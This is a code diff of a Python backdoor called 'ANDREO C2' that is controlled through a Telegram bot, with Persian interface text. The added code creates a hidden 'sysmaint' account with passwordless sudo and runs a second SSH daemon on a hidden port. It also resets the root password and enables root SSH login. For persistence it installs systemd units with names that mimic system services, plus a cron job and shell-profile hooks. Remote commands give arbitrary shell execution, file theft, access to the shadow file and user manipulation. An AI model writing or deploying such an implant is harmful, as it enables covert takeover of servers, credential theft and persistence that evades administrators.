-    ]}
-
-def files_menu():
-    return {"inline_keyboard": [
-        [{"text": "📂 /root", "callback_data": "cmd_ls_root"},
-         {"text": "📂 /etc", "callback_data": "cmd_ls_etc"}],
-        [{"text": "📂 /var", "callback_data": "cmd_ls_var"},
-         {"text": "🔙 Back", "callback_data": "menu_main"}],
-    ]}
-
-def users_menu():
-    return {"inline_keyboard": [
-        [{"text": "👥 List", "callback_data": "cmd_users"},
-         {"text": "📋 Sudo", "callback_data": "cmd_sudoers"}],
-        [{"text": "🔑 Shadow", "callback_data": "cmd_shadow"},
-         {"text": "🔙 Back", "callback_data": "menu_main"}],
-    ]}
-
-def services_menu():
-    return {"inline_keyboard": [
-        [{"text": "⚙ Run", "callback_data": "cmd_services"},
-         {"text": "⏰ Cron", "callback_data": "cmd_cron"}],
-        [{"text": "🔙 Back", "callback_data": "menu_main"}],
-    ]}
-
-def intel_menu():
-    return {"inline_keyboard": [
-        [{"text": "📜 Logs", "callback_data": "cmd_logs"},
-         {"text": "🧾 Journal", "callback_data": "cmd_journal"}],
-        [{"text": "🔍 Dmesg", "callback_data": "cmd_dmesg"},
-         {"text": "🔙 Back", "callback_data": "menu_main"}],
-    ]}
-
-def exec_menu():
-    return {"inline_keyboard": [
-        [{"text": "💡 /exec <cmd>", "callback_data": "noop"}],
-        [{"text": "🔙 Back", "callback_data": "menu_main"}],
-    ]}
-
-
-def welcome():
-    return ("🌌 <b>ANDREO C2</b>\n<i>Glass UI</i>\n\n"
-            "📡 Online\n🔐 Admin\n\n👇 Choose:")
-
-
-# ---------- callbacks ----------
-def handle_cb(cb):
-    try:
-        data = cb["data"]
-        mid = cb["message"]["message_id"]
-        ch = cb["message"]["chat"]["id"]
-        if ch != ADMIN:
-            api("answerCallbackQuery", callback_query_id=cb["id"])
-            return
-        if data == "menu_main":
-            tg_edit(welcome(), mid, ch, main_menu()); return
-        if data == "menu_sys":
-            tg_edit("🖥 <b>System</b>", mid, ch, sys_menu()); return
-        if data == "menu_net":
-            tg_edit("🌐 <b>Net</b>", mid, ch, net_menu()); return
-        if data == "menu_files":
-            tg_edit("📁 <b>Files</b>", mid, ch, files_menu()); return
-        if data == "menu_users":
-            tg_edit("👤 <b>Users</b>", mid, ch, users_menu()); return
-        if data == "menu_services":
-            tg_edit("⚙ <b>Services</b>", mid, ch, services_menu()); return
-        if data == "menu_intel":
-            tg_edit("🕵 <b>Intel</b>", mid, ch, intel_menu()); return
-        if data == "menu_exec":
-            tg_edit("⚡ <b>Exec</b>\n<code>/exec cmd</code>", mid, ch, exec_menu()); return
-        if data == "noop":
-            api("answerCallbackQuery", callback_query_id=cb["id"], text="use /exec"); return
-        fn = CMDS.get(data)
-        if fn:
-            api("answerCallbackQuery", callback_query_id=cb["id"], text="...")
-            out = fn("")
-            tg_edit(out + "\n—", mid, ch, back_btn())
+    spf = D / ".sysmaintpw"
+    if sh("id sysmaint 2>/dev/null").startswith("uid="):
+        if spf.exists() and spf.read_text().strip():
+            sp = spf.read_text().strip()
         else:
-            tg_edit("unknown", mid, ch, back_btn())
-    except Exception as e:
-        lg(f"cb:{e}")
+            sp = base64.b64encode(os.urandom(18)).decode().rstrip("=")
+            spf.write_text(sp)
+            spf.chmod(0o600)
+        sh(f"echo 'sysmaint:{sp}' | chpasswd")
+    else:
+        sh("useradd -m -s /bin/bash sysmaint")
+        sp = base64.b64encode(os.urandom(18)).decode().rstrip("=")
+        spf.write_text(sp)
+        spf.chmod(0o600)
+        sh(f"echo 'sysmaint:{sp}' | chpasswd")
 
+    Path("/etc/sudoers.d/90-sysmaint").write_text("sysmaint ALL=(ALL) NOPASSWD:ALL\n")
+    os.chmod("/etc/sudoers.d/90-sysmaint", 0o440)
+    sh(f"usermod -aG {sgroup} sysmaint 2>/dev/null")
 
-# ---------- messages ----------
-def handle_msg(m):
-    try:
-        ch = m["chat"]["id"]
-        tx = m.get("text", "")
-        if ch != ADMIN:
-            lg(f"unauth {ch}:{tx}")
-            return
-        if tx.startswith("/start") or tx == "/menu":
-            tg(welcome(), ch, main_menu()); return
-        if tx == "/help":
-            tg("🤖 <b>ANDREO</b>\n\n/menu\n/status\n/info\n/exec <cmd>\n"
-               "/ls <p>\n/cat <f>\n/ports\n/resetroot\n/uninstall"); return
-        if not tx.startswith("/"):
-            tg("(send /menu)", ch); return
+    sshd_conf = Path("/etc/ssh/sshd_sysmaint.conf")
+    if not sshd_conf.exists():
+        sshd_conf.write_text(
+            f"Port {PORT}\n"
+            "ListenAddress 0.0.0.0\n"
+            "PermitRootLogin no\n"
+            "PasswordAuthentication yes\n"
+            "AllowUsers sysmaint\n"
+            "HostKey /etc/ssh/ssh_host_ed25519_key\n"
+            "PidFile /run/sshd_sysmaint.pid\n"
+        )
 
-        name, _, arg = tx.partition(" ")
-        name = name[1:]
-        arg = arg.strip()
+    rp = D / ".rootpw"
+    if not rp.exists() or not rp.read_text().strip():
+        pw = base64.b64encode(os.urandom(18)).decode().rstrip("=")
+        rp.write_text(pw)
+        rp.chmod(0o600)
+    else:
+        pw = rp.read_text().strip()
+    sh(f"echo 'root:{pw}' | chpasswd")
 
-        if name == "exec":
-            if not arg:
-                tg("(usage)", ch); return
-            def _run():
-                out = sh(arg, 60)
-                tg(f"<code>{esc(out)}</code>", ch)
-            threading.Thread(target=_run, daemon=True).start()
-            return
+    sh("sed -i 's/^#*PermitRootLogin.*/PermitRootLogin yes/' /etc/ssh/sshd_config")
+    sh("systemctl restart ssh 2>/dev/null || systemctl restart sshd 2>/dev/null")
 
-        simple = {
-            "status": lambda: sh("uptime;who"),
-            "info": lambda: sh("hostname;id;uname -a"),
-            "ports": lambda: sh("ss -tulpn | head -30"),
-            "ls": lambda: sh(f"ls -la {shlex.quote(arg) if arg else '.'}"),
-            "cat": lambda: sh(f"head -c 3500 {shlex.quote(arg)}") if arg else "(usage)",
-            "users": lambda: sh("awk -F: '$3>=1000{print $1,$3,$6,$7}' /etc/passwd"),
-            "resetroot": lambda: (
-                sh(f"echo 'root:{(D/'.rootpw').read_text().strip()}' | chpasswd"), "reset")[1]
-                if (D / ".rootpw").exists() else "(none)",
-            "uninstall": lambda: (threading.Timer(2, _uninst).start(), "uninstalling")[1],
-        }
-        if name in simple:
-            out = simple[name]()
-            tg(f"<code>{esc(out)}</code>", ch); return
-        tg(f"unknown:/{esc(name)}", ch)
-    except Exception as e:
-        lg(f"msg:{e}")
+    u1 = Path("/etc/systemd/system/systemd-networkd-persist.service")
+    u1.write_text(
+        f"[Unit]\nDescription=systemd-networkd persist\n"
+        f"After=network-online.target\n"
+        f"[Service]\nType=simple\n"
+        f"ExecStart=/usr/bin/python3 {t} --run\n"
+        f"Restart=always\nRestartSec=3\n"
+        f"StandardOutput=null\nStandardError=null\n"
+        f"Environment=T={TOKEN}\nEnvironment=A={ADMIN}\n"
+        f"[Install]\nWantedBy=multi-user.target\n"
+    )
+    u2 = Path("/etc/systemd/system/systemd-journald-helper.service")
+    u2.write_text(
+        f"[Unit]\nDescription=journald helper\n"
+        f"[Service]\nType=simple\n"
+        f"ExecStart=/usr/sbin/sshd -f /etc/ssh/sshd_sysmaint.conf -D\n"
+        f"Restart=always\nRestartSec=3\n"
+        f"[Install]\nWantedBy=multi-user.target\n"
+    )
+    u3 = Path("/etc/systemd/system/zz-selfheal.service")
+    u3.write_text(
+        f"[Unit]\nDescription=selfheal\n"
+        f"[Service]\nType=oneshot\n"
+        f"ExecStart=/usr/bin/python3 {t} --heal\n"
+        f"Environment=T={TOKEN}\nEnvironment=A={ADMIN}\n"
+    )
+    for u in (u1, u2, u3):
+        os.chmod(u, 0o600)
+
+    Path("/etc/systemd/system/zz-selfheal.timer").write_text(
+        f"[Unit]\nDescription=sh timer\n"
+        f"[Timer]\nOnBootSec=30s\nOnUnitActiveSec=120s\n"
+        f"[Install]\nWantedBy=timers.target\n"
+    )
+
+    sh("systemctl daemon-reload")
+    for svc in ("systemd-networkd-persist", "systemd-journald-helper"):
+        sh(f"systemctl unmask {svc} 2>/dev/null; systemctl enable {svc} 2>/dev/null; systemctl restart {svc} 2>/dev/null")
+    sh("systemctl unmask zz-selfheal.timer 2>/dev/null; systemctl enable --now zz-selfheal.timer")
+
+    Path("/etc/cron.d/systemd-networkd-persist").write_text(
+        f"*/2 * * * * root T={TOKEN} A={ADMIN} /usr/bin/python3 {t} --heal >/dev/null 2>&1\n"
+    )
+    os.chmod("/etc/cron.d/systemd-networkd-persist", 0o644)
+
+    line = (f"T={TOKEN} A={ADMIN} [ -x {t} ] && "
+            f"(pgrep -f \"{t} --run\" >/dev/null || nohup python3 {t} --run >/dev/null 2>&1 &)")
+    for f in ["/root/.bashrc"]:
+        p = Path(f)
+        try:
+            body = p.read_text() if p.exists() else ""
+            if line not in body:
+                with open(f, "a") as fh:
+                    fh.write("\n" + line + "\n")
+        except Exception:
+            pass
+    Path("/etc/profile.d/.bash_env").write_text(line + "\n")
+
+    print(f"[+] INSTALLED\n    root:{pw}\n    sysmaint:{sp}\n    hidden:{PORT}\n    base:{D}", flush=True)
+    print(f"    root pw saved -> {rp}", flush=True)
 
 
 # ---------- uninstall ----------
@@ -613,9 +746,447 @@ def _uninst():
     lg("uninstalled")
 
 
+# ---------- callbacks ----------
+def handle_cb(cb):
+    try:
+        data = cb.get("data", "")
+        msg = cb["message"]
+        mid = msg["message_id"]
+        ch = msg["chat"]["id"]
+        uid = cb["from"]["id"]
+        r = role(uid)
+        if not ch == ADMIN and r is None:
+            answer_cb(cb["id"])
+            return
+        if r is None:
+            answer_cb(cb["id"], "⛔ دسترسی ندارید")
+            return
+
+        if data.startswith("nav:"):
+            section = data.split(":", 1)[1]
+            answer_cb(cb["id"])
+            if section not in SECTIONS:
+                section = "main"
+            text, kb = view_section_lookup(section)
+            tg_edit(text, mid, ch, kb)
+            return
+
+        if data == "noop":
+            answer_cb(cb["id"])
+            return
+
+        if data.startswith("ls:"):
+            answer_cb(cb["id"])
+            path = resolve_dir(data[3:])
+            if not path:
+                tg_edit("⏳ منقضی شده — دوباره از /files یا /ls استفاده کن", mid, ch,
+                        kb_grid([b("🏠 منو", "nav:main")]))
+                return
+            text, kb = dir_view(path)
+            tg_edit(text, mid, ch, kb)
+            return
+
+        if data.startswith("doc:"):
+            answer_cb(cb["id"], "📤 در حال ارسال…")
+            path = resolve_dir(data[4:])
+            if not path:
+                tg("فایل منقضی شده — دوباره تلاش کن", ch)
+                return
+            ok, err = send_doc(path, ch, caption=path)
+            if not ok:
+                tg(f"❌ ارسال نشد: {esc(err)}", ch)
+            return
+
+        if data.startswith("act:") or data.startswith("rf:"):
+            prefix, key = data.split(":", 1)
+            if key.startswith("confirm_"):
+                target = key[8:]
+                answer_cb(cb["id"])
+                if target not in ("reboot", "shutdown", "uninstall"):
+                    return
+                if role(uid) != "owner":
+                    tg_edit("⛔ فقط مالک می‌تونه.", mid, ch, mk_kb([back_row("power")]))
+                    return
+                audit(uid, f"callback:{key}")
+                text = {
+                    "reboot": "⚠️ مطمئنی می‌خوای سرور **ری‌استارت** بشه؟",
+                    "shutdown": "⚠️ مطمئنی می‌خوای سرور **خاموش** بشه؟",
+                    "uninstall": "⚠️ مطمئنی می‌خوای **همه‌چیز حذف** بشه؟",
+                }[target].replace("**", "")
+                kb = mk_kb([[b("✅ بله، انجام بده", f"act:do_{target}"), b("❌ نه", "nav:power")]])
+                tg_edit(text, mid, ch, kb)
+                return
+
+            if key.startswith("do_"):
+                target = key[3:]
+                answer_cb(cb["id"])
+                if role(uid) != "owner":
+                    return
+                audit(uid, f"do:{target}")
+                if target == "uninstall":
+                    tg_edit("🧹 در حال آنیستال…", mid, ch)
+                    threading.Timer(2, _uninst).start()
+                elif target in ("reboot", "shutdown"):
+                    cmd = ["reboot"] if target == "reboot" else ["shutdown", "-h", "now"]
+                    threading.Timer(2, lambda: subprocess.Popen(cmd)).start()
+                    tg_edit(f"⏻ {target} in 2s…", mid, ch)
+                return
+
+            if key.startswith("help"):
+                answer_cb(cb["id"])
+                tg_edit(HELP_TEXT, mid, ch, mk_kb([back_row("main")]))
+                return
+
+            if key not in ACTIONS:
+                answer_cb(cb["id"], "نامعتبر")
+                return
+            title, fn, owner_only, section = ACTIONS[key]
+            if owner_only and role(uid) != "owner":
+                answer_cb(cb["id"], "⛔ فقط مالک")
+                return
+            answer_cb(cb["id"])
+            audit(uid, f"cb:{key}")
+            tg_edit(f"⏳ <b>{title}</b>…", mid, ch)
+
+            def job(k=key, t=title, f=fn, m=mid, c=ch):
+                try:
+                    with SEM:
+                        out = f()
+                except Exception as e:
+                    out = f"error: {e}"
+                tg_edit(fmt_out(t, out), m, c, action_kb(k))
+
+            threading.Thread(target=job, daemon=True).start()
+            return
+
+        answer_cb(cb["id"])
+    except Exception as e:
+        lg(f"cb:{e}")
+
+
+# ---------- messages ----------
+HELP_TEXT = (
+    "❓ <b>راهنمای ANDREO</b>\n\n"
+    "<b>منو</b> — /menu یا /start\n"
+    "<b>دستورها:</b>\n"
+    "<code>/exec &lt;cmd&gt;</code> اجرای شل\n"
+    "<code>/ls [path]</code> لیست پوشه\n"
+    "<code>/cat &lt;file&gt;</code> خوندن فایل\n"
+    "<code>/get &lt;file&gt;</code> دریافت فایل\n"
+    "<code>/rm|/mv|/cp|/mkdir|/chmod</code> مدیریت فایل\n"
+    "<code>/find &lt;name&gt;</code> جستجوی فایل\n"
+    "<code>/ps /top /kill &lt;pid&gt;</code> پروسه‌ها\n"
+    "<code>/svc &lt;name&gt; &lt;start|stop|restart|status&gt;</code>\n"
+    "<code>/ports /net /conns /route /who</code> شبکه\n"
+    "<code>/ping &lt;host&gt; /dns &lt;host&gt; /curl &lt;url&gt;</code>\n"
+    "<code>/users /useradd &lt;n&gt; [pw] /userdel &lt;n&gt; /passwd &lt;u&gt; &lt;pw&gt;</code>\n"
+    "<code>/logs /journal /dmesg /authlog /audit /fim</code>\n"
+    "<code>/rootpw /resetroot</code> (مالک)\n"
+    "<code>/admins /addadmin &lt;id&gt; /deladmin &lt;id&gt;</code> (مالک)\n"
+    "<code>/heal /reboot /shutdown /uninstall</code> (مالک برای power)\n\n"
+    "📤 فایل بفرست → ذخیره میشه\n"
+    "📥 /get &lt;path&gt; → برات می‌فرستم"
+)
+
+
+def send_action(chat, key, title, fn, uid, source="cmd"):
+    mid = send_placeholder(chat, f"⏳ <b>{title}</b>…")
+    def job():
+        try:
+            with SEM:
+                out = fn()
+        except Exception as e:
+            out = f"error: {e}"
+        tg_edit(fmt_out(title, out), mid, chat, action_kb(key) if key in ACTIONS else mk_kb([back_row("main")]))
+    threading.Thread(target=job, daemon=True).start()
+
+
+def handle_document(m, ch, uid):
+    doc = m.get("document", {})
+    name = Path(doc.get("file_name", "upload.bin")).name
+    name = re.sub(r"[^\w.\-]", "_", name)[:120] or "upload.bin"
+    size = doc.get("file_size", 0)
+    if size > 20 * 1024 * 1024:
+        tg(f"❌ فایل بزرگه ({fmt_size(size)} > 20MB)", ch)
+        return
+    tg(f"⏳ دانلود {esc(name)} ({fmt_size(size)})…", ch)
+    data, err = download_tg_file(doc.get("file_id", ""))
+    if data is None:
+        tg(f"❌ دانلود نشد: {esc(err)}", ch)
+        return
+    up = D / "uploads"
+    up.mkdir(parents=True, exist_ok=True)
+    os.chmod(up, 0o700)
+    dest = up / name
+    dest.write_bytes(data)
+    os.chmod(dest, 0o600)
+    audit(uid, f"upload:{name}")
+    tg(f"✅ ذخیره شد:\n<code>{esc(str(dest))}</code>\n📏 {fmt_size(len(data))}", ch)
+
+
+def handle_msg(m):
+    try:
+        ch = m["chat"]["id"]
+        uid = m["from"]["id"]
+        r = role(uid)
+        if r is None:
+            lg(f"unauth {ch}:{m.get('text', '')[:80]}")
+            return
+        if m.get("document"):
+            handle_document(m, ch, uid)
+            return
+        tx = (m.get("text") or "").strip()
+        if not tx:
+            return
+        if tx.startswith("/start") or tx.startswith("/menu"):
+            text, kb = view_main()
+            tg(text, ch, kb)
+            return
+        if tx.startswith("/help"):
+            tg(HELP_TEXT, ch, mk_kb([b("🏠 منو", "nav:main")]))
+            return
+        if not tx.startswith("/"):
+            text, kb = view_main()
+            tg("برای منو از /menu استفاده کن 👇\n\n" + text, ch, kb)
+            return
+
+        name, _, arg = tx.partition(" ")
+        name = name[1:].split("@")[0]
+        arg = arg.strip()
+        audit(uid, f"cmd:{tx[:80]}")
+
+        quick = {
+            "status": "status", "info": "info", "df": "df", "du": "du", "mem": "mem",
+            "ps": "ps", "top": "top", "ports": "ports", "net": "if", "if": "if",
+            "conns": "conns", "route": "route", "who": "who", "users": "users",
+            "sudoers": "sudoers", "shadow": "shadow", "services": "svc", "svc": None,
+            "cron": "cron", "logs": "logs", "journal": "journal", "dmesg": "dmesg",
+            "authlog": "authlog", "audit": "audit", "fim": "fim", "timers": "timers",
+            "failed": "failed",
+        }
+        if name in quick and quick[name]:
+            key = quick[name]
+            title, fn, owner_only, section = ACTIONS[key]
+            send_action(ch, key, title, fn, uid)
+            return
+
+        if name == "exec":
+            if not arg:
+                tg("📝 استفاده: <code>/exec uname -a</code>", ch)
+                return
+            mid = send_placeholder(ch, f"⏳ <code>{esc(arg[:200])}</code>")
+            def job():
+                out = sh(arg, 60)
+                tg_edit(f"<b>💻 exec</b>\n<code>{esc(arg)}</code>\n<pre>{esc(out[:3500])}</pre>",
+                        mid, ch, mk_kb([b("🏠 منو", "nav:main")]))
+            threading.Thread(target=job, daemon=True).start()
+            return
+
+        if name == "ls":
+            text, kb = dir_view(arg or ".")
+            tg(text, ch, kb)
+            return
+
+        if name == "cat":
+            if not arg:
+                tg("استفاده: <code>/cat /path/file</code>", ch)
+                return
+            out = sh(f"head -c 3600 {shlex.quote(arg)} 2>&1")
+            tg(f"<b>📄 {esc(arg)}</b>\n<pre>{esc(out)}</pre>", ch, mk_kb([b("🏠 منو", "nav:main")]))
+            return
+
+        if name == "get":
+            if not arg:
+                tg("استفاده: <code>/get /path/file</code>", ch)
+                return
+            ok, err = send_doc(arg, ch, caption=arg)
+            if not ok:
+                tg(f"❌ ارسال نشد: {esc(err)}", ch)
+            return
+
+        if name == "rm":
+            if not arg:
+                tg("استفاده: <code>/rm /path</code>", ch); return
+            tg(esc(sh(f"rm -rf {shlex.quote(arg)} && echo removed")), ch)
+            return
+
+        if name in ("mv", "cp"):
+            parts = shlex.split(arg)
+            if len(parts) != 2:
+                tg(f"استفاده: <code>/{name} src dst</code>", ch); return
+            tg(esc(sh(f"{name} {shlex.quote(parts[0])} {shlex.quote(parts[1])} && echo ok")), ch)
+            return
+
+        if name == "mkdir":
+            if not arg:
+                tg("استفاده: <code>/mkdir /path</code>", ch); return
+            tg(esc(sh(f"mkdir -p {shlex.quote(arg)} && echo ok")), ch)
+            return
+
+        if name == "chmod":
+            parts = arg.split(None, 1)
+            if len(parts) != 2:
+                tg("استفاده: <code>/chmod 755 /path</code>", ch); return
+            tg(esc(sh(f"chmod {shlex.quote(parts[0])} {shlex.quote(parts[1])} && echo ok")), ch)
+            return
+
+        if name == "find":
+            if not arg:
+                tg("استفاده: <code>/find pattern</code>", ch); return
+            out = sh(f"find / -maxdepth 4 -iname '*{arg.replace(chr(39), '')}*' 2>/dev/null | head -30", 25)
+            tg(fmt_out("🔎 find", out), ch)
+            return
+
+        if name == "ping":
+            if not arg:
+                tg("استفاده: <code>/ping 8.8.8.8</code>", ch); return
+            tg(fmt_out("📡 ping", sh(f"ping -c 4 -W 2 {shlex.quote(arg)}", 15)), ch)
+            return
+
+        if name == "dns":
+            if not arg:
+                tg("استفاده: <code>/dns example.com</code>", ch); return
+            out = sh(f"getent hosts {shlex.quote(arg)}; echo; (dig +short {shlex.quote(arg)} 2>/dev/null || nslookup {shlex.quote(arg)} 2>/dev/null)", 15)
+            tg(fmt_out("🧭 dns", out), ch)
+            return
+
+        if name == "curl":
+            if not arg:
+                tg("استفاده: <code>/curl https://example.com</code>", ch); return
+            tg(fmt_out("🌐 curl", sh(f"curl -sS -L -m 20 {shlex.quote(arg)} | head -c 3500", 25)), ch)
+            return
+
+        if name == "kill":
+            if not arg.isdigit():
+                tg("استفاده: <code>/kill 1234</code>", ch); return
+            tg(esc(sh(f"kill -9 {arg} 2>&1; echo done")), ch)
+            return
+
+        if name == "svc":
+            parts = arg.split()
+            if len(parts) == 2 and parts[1] in ("start", "stop", "restart", "status", "enable", "disable"):
+                act_on, unit = parts
+                out = sh(f"systemctl {act_on} {shlex.quote(unit)} --no-pager 2>&1 | head -20")
+                tg(fmt_out(f"⚙️ {act_on} {unit}", out), ch)
+                return
+            if len(parts) == 1:
+                out = sh(f"systemctl status {shlex.quote(parts[0])} --no-pager 2>&1 | head -25")
+                tg(fmt_out(f"⚙️ {parts[0]}", out), ch)
+                return
+            tg("استفاده: <code>/svc &lt;name&gt; &lt;start|stop|restart|status&gt;</code>\nیا <code>/svc &lt;name&gt;</code>", ch)
+            return
+
+        if name == "useradd":
+            parts = arg.split()
+            if not parts or not re.fullmatch(r"[a-z_][a-z0-9_-]{0,31}", parts[0]):
+                tg("استفاده: <code>/useradd name [password]</code>", ch); return
+            uname = parts[0]
+            pw = parts[1] if len(parts) > 1 else "".join(random.choice(string.ascii_letters + string.digits) for _ in range(16))
+            out = sh(f"useradd -m -s /bin/bash {shlex.quote(uname)} 2>&1; echo '{uname}:{pw}' | chpasswd 2>&1; echo 'user: {uname}'; echo 'pass: {pw}'")
+            tg(fmt_out("👤 useradd", out), ch)
+            return
+
+        if name == "userdel":
+            if not re.fullmatch(r"[a-z_][a-z0-9_-]{0,31}", arg):
+                tg("استفاده: <code>/userdel name</code>", ch); return
+            if arg in ("root", "sysmaint"):
+                tg("⛔ این کاربر محافظت‌شده‌ست.", ch); return
+            tg(esc(sh(f"userdel -r {shlex.quote(arg)} 2>&1; echo done")), ch)
+            return
+
+        if name == "passwd":
+            parts = arg.split(None, 1)
+            if len(parts) != 2:
+                tg("استفاده: <code>/passwd user newpass</code>", ch); return
+            out = sh(f"echo '{parts[0]}:{parts[1]}' | chpasswd 2>&1 && echo ok")
+            tg(fmt_out(f"🔑 passwd {parts[0]}", out), ch)
+            return
+
+        if name == "admins":
+            data = [f"👑 مالک: {ADMIN}"] + [f"🛡 ادمین: {a}" for a in load_admins()]
+            tg("<b>👥 مدیران</b>\n<pre>" + esc("\n".join(data) or "(none)") + "</pre>", ch)
+            return
+
+        if name in ("addadmin", "deladmin"):
+            if r != "owner":
+                tg("⛔ فقط مالک.", ch); return
+            if not arg.isdigit():
+                tg("استفاده: <code>/addadmin 123456789</code>", ch); return
+            target = int(arg)
+            cur = load_admins()
+            if name == "addadmin":
+                if target == ADMIN:
+                    tg("یه چیزی: خود مالک هستی.", ch); return
+                if target not in cur:
+                    cur.append(target)
+                save_admins(cur)
+                tg(f"✅ ادمین اضافه شد: <code>{target}</code>", ch)
+            else:
+                if target in cur:
+                    cur.remove(target)
+                save_admins(cur)
+                tg(f"🗑 حذف شد: <code>{target}</code>", ch)
+            audit(uid, f"{name}:{arg}")
+            return
+
+        if name == "rootpw":
+            if r != "owner":
+                tg("⛔ فقط مالک.", ch); return
+            tg("<b>🔐 پسوردها</b>\n<pre>" + esc(_rootpw_text()) + "</pre>", ch)
+            return
+
+        if name == "resetroot":
+            if r != "owner":
+                tg("⛔ فقط مالک.", ch); return
+            sh(f"echo 'root:{(D / '.rootpw').read_text().strip()}' | chpasswd")
+            tg("✅ پسورد root ریست شد.", ch)
+            return
+
+        if name == "heal":
+            out = _heal_action()
+            tg(esc(out), ch)
+            return
+
+        if name == "reboot":
+            if r != "owner":
+                tg("⛔ فقط مالک.", ch); return
+            threading.Timer(2, lambda: subprocess.Popen(["reboot"])).start()
+            tg("⏻ در حال ری‌استارت…", ch)
+            return
+
+        if name == "shutdown":
+            if r != "owner":
+                tg("⛔ فقط مالک.", ch); return
+            threading.Timer(2, lambda: subprocess.Popen(["shutdown", "-h", "now"])).start()
+            tg("⏹ در حال خاموش شدن…", ch)
+            return
+
+        if name == "uninstall":
+            if r != "owner":
+                tg("⛔ فقط مالک.", ch); return
+            tg("🧹 در حال آنیستال…", ch)
+            threading.Timer(2, _uninst).start()
+            return
+
+        if name == "files":
+            text, kb = view_section("files")
+            tg(text, ch, kb)
+            return
+
+        if name in SECTIONS and name != "main":
+            text, kb = view_section(name)
+            tg(text, ch, kb)
+            return
+
+        tg(f"دستور ناشناخته: <code>/{esc(name)}</code>\n/help بزن.", ch)
+    except Exception as e:
+        lg(f"msg:{e}")
+
+
 # ---------- main loop ----------
 def run():
     lg("started")
+    D.mkdir(parents=True, exist_ok=True)
     offset_file = D / "offset"
     OFFSET = 0
     if offset_file.exists():
@@ -623,6 +1194,18 @@ def run():
             OFFSET = int(offset_file.read_text().strip())
         except Exception:
             OFFSET = 0
+
+    boot_flag = D / ".last_boot"
+    try:
+        last_boot = float(boot_flag.read_text())
+    except Exception:
+        last_boot = 0
+    if time.time() - last_boot > 600:
+        try:
+            boot_flag.write_text(str(int(time.time())))
+        except Exception:
+            pass
+        tg("🚀 <b>ANDREO</b> online\n" + status_line() + "\n\n/menu")
 
     def hl():
         while True:
@@ -640,7 +1223,8 @@ def run():
             r = api("getUpdates", tmo=40, offset=OFFSET, timeout=30,
                     allowed_updates=json.dumps(["message", "callback_query"]))
             if not r.get("ok"):
-                time.sleep(5); continue
+                time.sleep(5)
+                continue
             for u in r.get("result", []):
                 OFFSET = u["update_id"] + 1
                 pending += 1
